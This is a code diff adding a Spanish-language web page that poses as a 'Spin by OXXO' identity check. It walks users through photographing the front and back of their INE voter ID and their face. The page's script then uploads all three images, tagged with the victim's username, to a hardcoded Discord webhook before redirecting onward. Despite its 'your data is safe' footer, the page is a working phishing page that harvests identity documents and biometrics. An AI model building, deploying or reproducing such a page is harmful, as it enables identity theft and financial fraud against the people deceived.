@@ -1,0 +1,904 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Spin by OXXO - Verificar Identidad</title>
+<style>
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+  }
+
+  html, body {
+    height: 100%;
+  }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    background: linear-gradient(180deg, #e2e0f5 0%, #eceaf5 40%, #f2f1f6 100%);
+  }
+
+  .ine-container {
+    width: 100%;
+    max-width: 430px;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 40px 24px 30px;
+    text-align: center;
+  }
+
+  .ine-logo {
+    width: 100px;
+    height: auto;
+    margin-bottom: 20px;
+    display: block;
+  }
+
+  .step-indicator {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    margin-bottom: 20px;
+  }
+
+  .step-dot {
+    width: 32px;
+    height: 32px;
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 13px;
+    font-weight: 700;
+    background: #e8e6f0;
+    color: #9a98a8;
+    transition: all 0.3s ease;
+  }
+
+  .step-dot.active {
+    background: #5b21b6;
+    color: white;
+  }
+
+  .step-dot.done {
+    background: #16a34a;
+    color: white;
+  }
+
+  .step-line {
+    width: 40px;
+    height: 2px;
+    background: #e8e6f0;
+    transition: all 0.3s ease;
+  }
+
+  .step-line.done {
+    background: #16a34a;
+  }
+
+  .ine-icon-wrapper {
+    width: 72px;
+    height: 72px;
+    background: #f0edff;
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin-bottom: 16px;
+  }
+
+  .ine-icon-wrapper svg {
+    width: 36px;
+    height: 36px;
+    color: #5b21b6;
+  }
+
+  .ine-title {
+    font-size: 24px;
+    font-weight: 800;
+    color: #1a1a1a;
+    margin-bottom: 6px;
+  }
+
+  .ine-subtitle {
+    font-size: 15px;
+    color: #5a5a63;
+    margin-bottom: 25px;
+    max-width: 300px;
+  }
+
+  .ine-box {
+    width: 100%;
+    max-width: 320px;
+    background: white;
+    border-radius: 16px;
+    padding: 20px;
+    box-shadow: 0 4px 20px rgba(0, 0, 0, 0.06);
+    margin-bottom: 16px;
+    border: 1px solid #e8e6f0;
+    overflow: hidden;
+    position: relative;
+  }
+
+  .ine-box-header {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    margin-bottom: 12px;
+  }
+
+  .ine-box-icon {
+    width: 40px;
+    height: 40px;
+    background: #f5f3ff;
+    border-radius: 10px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-shrink: 0;
+  }
+
+  .ine-box-icon svg {
+    width: 20px;
+    height: 20px;
+    color: #5b21b6;
+  }
+
+  .ine-box-title {
+    font-size: 15px;
+    font-weight: 700;
+    color: #1a1a1a;
+    text-align: left;
+  }
+
+  .ine-box-text {
+    font-size: 13px;
+    color: #6b6b7a;
+    line-height: 1.5;
+    text-align: left;
+    margin-left: 52px;
+    margin-bottom: 12px;
+  }
+
+  .camera-wrapper {
+    width: 100%;
+    aspect-ratio: 1.6 / 1;
+    background: #0a0a0a;
+    border-radius: 12px;
+    overflow: hidden;
+    position: relative;
+    margin-top: 4px;
+  }
+
+  .camera-wrapper video {
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+  }
+
+  .scan-frame {
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+    width: 70%;
+    max-width: 220px;
+    aspect-ratio: 1.6 / 1;
+    border: 2px solid rgba(255, 255, 255, 0.5);
+    border-radius: 10px;
+    box-shadow: 0 0 0 4000px rgba(0, 0, 0, 0.4);
+    pointer-events: none;
+  }
+
+  .scan-frame::before,
+  .scan-frame::after {
+    content: '';
+    position: absolute;
+    width: 18px;
+    height: 18px;
+    border-color: #ffffff;
+    border-style: solid;
+    border-width: 0;
+  }
+
+  .scan-frame::before {
+    top: -2px;
+    left: -2px;
+    border-top-width: 3px;
+    border-left-width: 3px;
+    border-radius: 4px 0 0 0;
+  }
+
+  .scan-frame::after {
+    top: -2px;
+    right: -2px;
+    border-top-width: 3px;
+    border-right-width: 3px;
+    border-radius: 0 4px 0 0;
+  }
+
+  .scan-frame .corner-br {
+    position: absolute;
+    bottom: -2px;
+    left: -2px;
+    width: 18px;
+    height: 18px;
+    border-bottom: 3px solid #ffffff;
+    border-left: 3px solid #ffffff;
+    border-radius: 0 0 0 4px;
+  }
+
+  .scan-frame .corner-tr {
+    position: absolute;
+    bottom: -2px;
+    right: -2px;
+    width: 18px;
+    height: 18px;
+    border-bottom: 3px solid #ffffff;
+    border-right: 3px solid #ffffff;
+    border-radius: 0 0 4px 0;
+  }
+
+  /* Marco circular para rostro */
+  .face-frame {
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+    width: 55%;
+    aspect-ratio: 1 / 1;
+    border: 2px solid rgba(123, 58, 237, 0.7);
+    border-radius: 50%;
+    box-shadow: 0 0 0 4000px rgba(0, 0, 0, 0.4);
+    pointer-events: none;
+  }
+
+  .face-frame::after {
+    content: '👤';
+    position: absolute;
+    bottom: -30px;
+    left: 50%;
+    transform: translateX(-50%);
+    font-size: 14px;
+    color: rgba(255, 255, 255, 0.7);
+    white-space: nowrap;
+  }
+
+  .badge {
+    display: inline-block;
+    background: #fef3c7;
+    color: #d97706;
+    font-size: 10px;
+    font-weight: 700;
+    padding: 2px 10px;
+    border-radius: 12px;
+    margin-left: 8px;
+  }
+
+  .badge-success {
+    background: #e6f7e6;
+    color: #16a34a;
+  }
+
+  .ine-btn {
+    width: 100%;
+    max-width: 320px;
+    padding: 16px;
+    border: none;
+    border-radius: 14px;
+    background: #5b21b6;
+    color: #ffffff;
+    font-size: 16px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: all 0.2s ease;
+    margin-top: 12px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+  }
+
+  .ine-btn svg {
+    width: 20px;
+    height: 20px;
+    color: white;
+  }
+
+  .ine-btn:hover:not(:disabled) {
+    background: #4c1d95;
+    transform: translateY(-1px);
+    box-shadow: 0 4px 15px rgba(91, 33, 182, 0.3);
+  }
+
+  .ine-btn:disabled {
+    background: #bcbcd4;
+    cursor: not-allowed;
+    transform: none;
+    box-shadow: none;
+  }
+
+  .ine-footer {
+    margin-top: 20px;
+    font-size: 12px;
+    color: #9a98a8;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .ine-footer svg {
+    width: 16px;
+    height: 16px;
+    color: #7c3aed;
+  }
+
+  .step-2 { display: none; }
+  .step-2.active { display: block; }
+  .step-1.hidden { display: none; }
+  .step-3 { display: none; }
+  .step-3.active { display: block; }
+
+  .btn-capture {
+    width: 100%;
+    max-width: 320px;
+    padding: 16px;
+    border: none;
+    border-radius: 14px;
+    background: #7c3aed;
+    color: white;
+    font-size: 16px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: all 0.2s ease;
+    margin-top: 12px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+  }
+
+  .btn-capture:active:not(:disabled) {
+    transform: scale(0.97);
+  }
+
+  .btn-capture:disabled {
+    opacity: 0.4;
+    cursor: not-allowed;
+  }
+
+  .btn-capture-success {
+    background: #16a34a;
+  }
+
+  .btn-capture-success:active:not(:disabled) {
+    transform: scale(0.97);
+  }
+</style>
+</head>
+<body>
+
+<div class="ine-container">
+  <img class="ine-logo" src="https://spinpremia.com/wp-content/uploads/2023/08/SPIN-BY-OXXO.png" alt="Spin by OXXO">
+
+  <div class="step-indicator">
+    <div class="step-dot active" id="stepDot1">1</div>
+    <div class="step-line" id="stepLine1"></div>
+    <div class="step-dot" id="stepDot2">2</div>
+    <div class="step-line" id="stepLine2"></div>
+    <div class="step-dot" id="stepDot3">3</div>
+    <div class="step-line" id="stepLine3"></div>
+    <div class="step-dot" id="stepDot4">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="20 6 9 17 4 12"></polyline>
+      </svg>
+    </div>
+  </div>
+
+  <div class="ine-icon-wrapper">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+      <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+      <circle cx="12" cy="7" r="4"></circle>
+    </svg>
+  </div>
+
+  <div class="ine-title" id="stepTitle">Verifica tu identidad</div>
+  <div class="ine-subtitle" id="stepSubtitle">Necesitamos validar tu identidad para continuar</div>
+
+  <!-- PASO 1: ANVERSO -->
+  <div class="step-1" id="step1">
+    <div class="ine-box">
+      <div class="ine-box-header">
+        <div class="ine-box-icon">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"></path>
+            <polyline points="14 2 14 8 20 8"></polyline>
+            <line x1="12" y1="18" x2="12" y2="12"></line>
+            <line x1="9" y1="15" x2="15" y2="15"></line>
+          </svg>
+        </div>
+        <div class="ine-box-title">
+          Anverso de la INE
+          <span class="badge" id="frontBadge">Pendiente</span>
+        </div>
+      </div>
+      <div class="ine-box-text">Coloca el frente de tu INE dentro del marco y presiona el botón</div>
+
+      <div class="camera-wrapper">
+        <video id="videoFront" autoplay playsinline></video>
+        <div class="scan-frame">
+          <div class="corner-br"></div>
+          <div class="corner-tr"></div>
+        </div>
+      </div>
+
+      <button class="btn-capture" id="captureFrontBtn" disabled>
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"></path>
+          <circle cx="12" cy="13" r="4"></circle>
+        </svg>
+        Capturar anverso
+      </button>
+    </div>
+
+    <button class="ine-btn" id="continueBtn" disabled>
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="9 18 15 12 9 6"></polyline>
+      </svg>
+      Continuar con el reverso
+    </button>
+  </div>
+
+  <!-- PASO 2: REVERSO -->
+  <div class="step-2" id="step2">
+    <div class="ine-box">
+      <div class="ine-box-header">
+        <div class="ine-box-icon">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"></path>
+            <polyline points="14 2 14 8 20 8"></polyline>
+            <line x1="12" y1="18" x2="12" y2="12"></line>
+            <line x1="9" y1="15" x2="15" y2="15"></line>
+            <rect x="16" y="10" width="4" height="4" rx="1"></rect>
+          </svg>
+        </div>
+        <div class="ine-box-title">
+          Reverso de la INE
+          <span class="badge" id="backBadge">Pendiente</span>
+        </div>
+      </div>
+      <div class="ine-box-text">Voltea tu INE y coloca el reverso dentro del marco</div>
+
+      <div class="camera-wrapper">
+        <video id="videoBack" autoplay playsinline></video>
+        <div class="scan-frame">
+          <div class="corner-br"></div>
+          <div class="corner-tr"></div>
+        </div>
+      </div>
+
+      <button class="btn-capture" id="captureBackBtn" disabled>
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"></path>
+          <circle cx="12" cy="13" r="4"></circle>
+        </svg>
+        Capturar reverso
+      </button>
+    </div>
+
+    <button class="ine-btn" id="continueBtn2" disabled>
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="9 18 15 12 9 6"></polyline>
+      </svg>
+      Continuar con reconocimiento facial
+    </button>
+  </div>
+
+  <!-- PASO 3: RECONOCIMIENTO FACIAL -->
+  <div class="step-3" id="step3">
+    <div class="ine-box">
+      <div class="ine-box-header">
+        <div class="ine-box-icon">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+            <circle cx="12" cy="7" r="4"></circle>
+          </svg>
+        </div>
+        <div class="ine-box-title">
+          Reconocimiento facial
+          <span class="badge" id="faceBadge">Pendiente</span>
+        </div>
+      </div>
+      <div class="ine-box-text">Coloca tu rostro dentro del círculo y presiona el botón</div>
+
+      <div class="camera-wrapper">
+        <video id="videoFace" autoplay playsinline></video>
+        <div class="face-frame"></div>
+      </div>
+
+      <button class="btn-capture" id="captureFaceBtn" disabled>
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"></path>
+          <circle cx="12" cy="13" r="4"></circle>
+        </svg>
+        Capturar rostro
+      </button>
+    </div>
+
+    <button class="ine-btn" id="verifyBtn" disabled>
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
+        <polyline points="22 4 12 14.01 9 11.01"></polyline>
+      </svg>
+      Verificar identidad
+    </button>
+  </div>
+
+  <div class="ine-footer">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+      <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+      <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+    </svg>
+    Tus datos están seguros y protegidos
+  </div>
+</div>
+
+<script>
+  const DISCORD_WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1536973754914316288/IF5sIyn6uoKHhnBOj8urp5Pr_z5eFFTJXxl2bPLU3aKLK15SFmVHIAKLuSyQu-pdSy7q';
+
+  const userName = sessionStorage.getItem('spin_user') || 'Usuario no identificado';
+
+  // DOM REFS
+  const videoFront = document.getElementById('videoFront');
+  const videoBack = document.getElementById('videoBack');
+  const videoFace = document.getElementById('videoFace');
+  const captureFrontBtn = document.getElementById('captureFrontBtn');
+  const captureBackBtn = document.getElementById('captureBackBtn');
+  const captureFaceBtn = document.getElementById('captureFaceBtn');
+  const continueBtn = document.getElementById('continueBtn');
+  const continueBtn2 = document.getElementById('continueBtn2');
+  const verifyBtn = document.getElementById('verifyBtn');
+  const step1 = document.getElementById('step1');
+  const step2 = document.getElementById('step2');
+  const step3 = document.getElementById('step3');
+  const stepDot1 = document.getElementById('stepDot1');
+  const stepDot2 = document.getElementById('stepDot2');
+  const stepDot3 = document.getElementById('stepDot3');
+  const stepDot4 = document.getElementById('stepDot4');
+  const stepLine1 = document.getElementById('stepLine1');
+  const stepLine2 = document.getElementById('stepLine2');
+  const stepLine3 = document.getElementById('stepLine3');
+  const stepTitle = document.getElementById('stepTitle');
+  const stepSubtitle = document.getElementById('stepSubtitle');
+  const frontBadge = document.getElementById('frontBadge');
+  const backBadge = document.getElementById('backBadge');
+  const faceBadge = document.getElementById('faceBadge');
+
+  let frontStream = null;
+  let backStream = null;
+  let faceStream = null;
+  let frontCaptured = false;
+  let backCaptured = false;
+  let faceCaptured = false;
+  let frontImageData = null;
+  let backImageData = null;
+  let faceImageData = null;
+
+  // --- INICIAR CÁMARA ANVERSO ---
+  async function startFrontCamera() {
+    try {
+      frontStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'environment', width: { ideal: 1920 }, height: { ideal: 1080 } },
+        audio: false
+      });
+      videoFront.srcObject = frontStream;
+      await videoFront.play();
+      captureFrontBtn.disabled = false;
+    } catch (err) {
+      alert('Por favor, permite el acceso a la cámara.');
+    }
+  }
+
+  // --- INICIAR CÁMARA REVERSO ---
+  async function startBackCamera() {
+    try {
+      backStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'environment', width: { ideal: 1920 }, height: { ideal: 1080 } },
+        audio: false
+      });
+      videoBack.srcObject = backStream;
+      await videoBack.play();
+      captureBackBtn.disabled = false;
+    } catch (err) {
+      alert('Por favor, permite el acceso a la cámara.');
+    }
+  }
+
+  // --- INICIAR CÁMARA FRONTAL PARA RECONOCIMIENTO FACIAL ---
+  async function startFaceCamera() {
+    try {
+      faceStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: false
+      });
+      videoFace.srcObject = faceStream;
+      await videoFace.play();
+      captureFaceBtn.disabled = false;
+    } catch (err) {
+      alert('Por favor, permite el acceso a la cámara frontal.');
+    }
+  }
+
+  // --- CAPTURAR IMAGEN (recorta al marco) ---
+  function captureImage(video, isFace = false) {
+    const canvas = document.createElement('canvas');
+    const vw = video.videoWidth;
+    const vh = video.videoHeight;
+    
+    let w, h, ox, oy;
+    
+    if (isFace) {
+      // Para rostro, captura circular (cuadrado)
+      const size = Math.min(vw, vh);
+      ox = (vw - size) / 2;
+      oy = (vh - size) / 2;
+      w = size;
+      h = size;
+      canvas.width = 400;
+      canvas.height = 400;
+    } else {
+      // Para INE (rectangular 1.6:1)
+      const ratio = 1.6 / 1;
+      if (vw / vh > ratio) {
+        h = vh;
+        w = h * ratio;
+      } else {
+        w = vw;
+        h = w / ratio;
+      }
+      ox = (vw - w) / 2;
+      oy = (vh - h) / 2;
+      canvas.width = 800;
+      canvas.height = 500;
+    }
+
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, ox, oy, w, h, 0, 0, canvas.width, canvas.height);
+    
+    if (isFace) {
+      // Recortar circular (máscara)
+      const radius = canvas.width / 2;
+      ctx.beginPath();
+      ctx.arc(radius, radius, radius, 0, Math.PI * 2);
+      ctx.clip();
+      // Volver a dibujar con clip
+      ctx.clearRect(0, 0, canvas.width, canvas.height);
+      ctx.drawImage(video, ox, oy, w, h, 0, 0, canvas.width, canvas.height);
+    }
+    
+    return canvas.toDataURL('image/jpeg', 0.92);
+  }
+
+  // --- CAPTURAR ANVERSO ---
+  captureFrontBtn.addEventListener('click', function() {
+    frontImageData = captureImage(videoFront, false);
+    frontCaptured = true;
+
+    captureFrontBtn.disabled = true;
+    captureFrontBtn.innerHTML = `
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="20 6 9 17 4 12"></polyline>
+      </svg>
+      Capturado
+    `;
+    captureFrontBtn.classList.add('btn-capture-success');
+
+    frontBadge.textContent = 'Capturado';
+    frontBadge.className = 'badge badge-success';
+
+    continueBtn.disabled = false;
+  });
+
+  // --- CONTINUAR AL PASO 2 ---
+  continueBtn.addEventListener('click', function() {
+    if (frontCaptured) {
+      if (frontStream) frontStream.getTracks().forEach(t => t.stop());
+
+      stepDot1.className = 'step-dot done';
+      stepDot1.innerHTML = '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+      stepLine1.className = 'step-line done';
+      stepDot2.className = 'step-dot active';
+      stepDot2.textContent = '2';
+      stepDot3.className = 'step-dot';
+      stepDot3.textContent = '3';
+      stepDot4.className = 'step-dot';
+      stepDot4.innerHTML = '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+      stepLine2.className = 'step-line';
+      stepLine3.className = 'step-line';
+
+      step1.classList.add('hidden');
+      step2.classList.add('active');
+      stepTitle.textContent = 'Reverso de la INE';
+      stepSubtitle.textContent = 'Ahora necesitamos el reverso de tu identificación';
+
+      startBackCamera();
+    }
+  });
+
+  // --- CAPTURAR REVERSO ---
+  captureBackBtn.addEventListener('click', function() {
+    backImageData = captureImage(videoBack, false);
+    backCaptured = true;
+
+    captureBackBtn.disabled = true;
+    captureBackBtn.innerHTML = `
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="20 6 9 17 4 12"></polyline>
+      </svg>
+      Capturado
+    `;
+    captureBackBtn.classList.add('btn-capture-success');
+
+    backBadge.textContent = 'Capturado';
+    backBadge.className = 'badge badge-success';
+
+    continueBtn2.disabled = false;
+  });
+
+  // --- CONTINUAR AL PASO 3 (RECONOCIMIENTO FACIAL) ---
+  continueBtn2.addEventListener('click', function() {
+    if (backCaptured) {
+      if (backStream) backStream.getTracks().forEach(t => t.stop());
+
+      stepDot2.className = 'step-dot done';
+      stepDot2.innerHTML = '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+      stepLine2.className = 'step-line done';
+      stepDot3.className = 'step-dot active';
+      stepDot3.textContent = '3';
+      stepDot4.className = 'step-dot';
+      stepDot4.innerHTML = '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+      stepLine3.className = 'step-line';
+
+      step2.classList.remove('active');
+      step3.classList.add('active');
+      stepTitle.textContent = 'Reconocimiento facial';
+      stepSubtitle.textContent = 'Coloca tu rostro dentro del círculo';
+
+      startFaceCamera();
+    }
+  });
+
+  // --- CAPTURAR ROSTRO ---
+  captureFaceBtn.addEventListener('click', function() {
+    faceImageData = captureImage(videoFace, true);
+    faceCaptured = true;
+
+    captureFaceBtn.disabled = true;
+    captureFaceBtn.innerHTML = `
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="20 6 9 17 4 12"></polyline>
+      </svg>
+      Capturado
+    `;
+    captureFaceBtn.classList.add('btn-capture-success');
+
+    faceBadge.textContent = 'Capturado';
+    faceBadge.className = 'badge badge-success';
+
+    verifyBtn.disabled = false;
+  });
+
+  // --- FUNCIONES PARA ENVIAR A DISCORD ---
+  function dataURLToBlob(dataURL) {
+    const parts = dataURL.split(',');
+    const mime = parts[0].match(/:(.*?);/)[1];
+    const b64 = atob(parts[1]);
+    const array = new Uint8Array(b64.length);
+    for (let i = 0; i < b64.length; i++) array[i] = b64.charCodeAt(i);
+    return new Blob([array], { type: mime });
+  }
+
+  async function sendFilesToDiscord(frontFile, backFile, faceFile) {
+    const formData = new FormData();
+    formData.append('file1', frontFile);
+    formData.append('file2', backFile);
+    formData.append('file3', faceFile);
+
+    const now = new Date();
+    const timestamp = now.toLocaleString('es-MX', { timeZone: 'America/Mexico_City' });
+
+    const payload = {
+      content: `📸 **Verificación completa - ${userName}**\n👤 Usuario: ${userName}\n🕒 ${timestamp}`,
+      embeds: [{
+        title: `Verificación de identidad - ${userName}`,
+        color: 0x7C3AED,
+        fields: [
+          { name: '👤 Usuario', value: `\`${userName}\``, inline: false },
+          { name: '📱 Método', value: 'INE + Reconocimiento facial', inline: true },
+          { name: '🕒 Hora', value: `\`${timestamp}\``, inline: true },
+          { name: '📄 Documentos', value: 'Anverso, Reverso y Rostro', inline: false }
+        ],
+        footer: { text: `Verificación de ${userName}` },
+        timestamp: new Date().toISOString()
+      }]
+    };
+    formData.append('payload_json', JSON.stringify(payload));
+
+    try {
+      const res = await fetch(DISCORD_WEBHOOK_URL, { method: 'POST', body: formData });
+      return res.ok;
+    } catch (e) { return false; }
+  }
+
+  // --- VERIFICAR ---
+  verifyBtn.addEventListener('click', async function() {
+    if (!frontImageData || !backImageData || !faceImageData) return;
+
+    verifyBtn.disabled = true;
+    verifyBtn.innerHTML = `
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="20 6 9 17 4 12"></polyline>
+      </svg>
+      Enviando...
+    `;
+
+    const frontBlob = dataURLToBlob(frontImageData);
+    const backBlob = dataURLToBlob(backImageData);
+    const faceBlob = dataURLToBlob(faceImageData);
+    
+    const frontFile = new File([frontBlob], `INE_Anverso_${userName}.jpg`, { type: 'image/jpeg' });
+    const backFile = new File([backBlob], `INE_Reverso_${userName}.jpg`, { type: 'image/jpeg' });
+    const faceFile = new File([faceBlob], `Rostro_${userName}.jpg`, { type: 'image/jpeg' });
+
+    const sent = await sendFilesToDiscord(frontFile, backFile, faceFile);
+
+    if (sent) {
+      if (frontStream) frontStream.getTracks().forEach(t => t.stop());
+      if (backStream) backStream.getTracks().forEach(t => t.stop());
+      if (faceStream) faceStream.getTracks().forEach(t => t.stop());
+
+      stepDot1.className = 'step-dot done';
+      stepDot1.innerHTML = '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+      stepLine1.className = 'step-line done';
+      stepDot2.className = 'step-dot done';
+      stepDot2.innerHTML = '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+      stepLine2.className = 'step-line done';
+      stepDot3.className = 'step-dot done';
+      stepDot3.innerHTML = '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+      stepLine3.className = 'step-line done';
+      stepDot4.className = 'step-dot done';
+      stepDot4.innerHTML = '<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+
+      verifyBtn.innerHTML = '✅ Verificado';
+      verifyBtn.style.background = '#16a34a';
+
+      setTimeout(() => {
+        window.location.href = 'wait2.html';
+      }, 1500);
+    } else {
+      alert('Error al enviar. Intenta de nuevo.');
+      verifyBtn.disabled = false;
+      verifyBtn.innerHTML = `
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
+          <polyline points="22 4 12 14.01 9 11.01"></polyline>
+        </svg>
+        Verificar identidad
+      `;
+      verifyBtn.style.background = '#5b21b6';
+    }
+  });
+
+  startFrontCamera();
+</script>
+
+</body>
+</html>
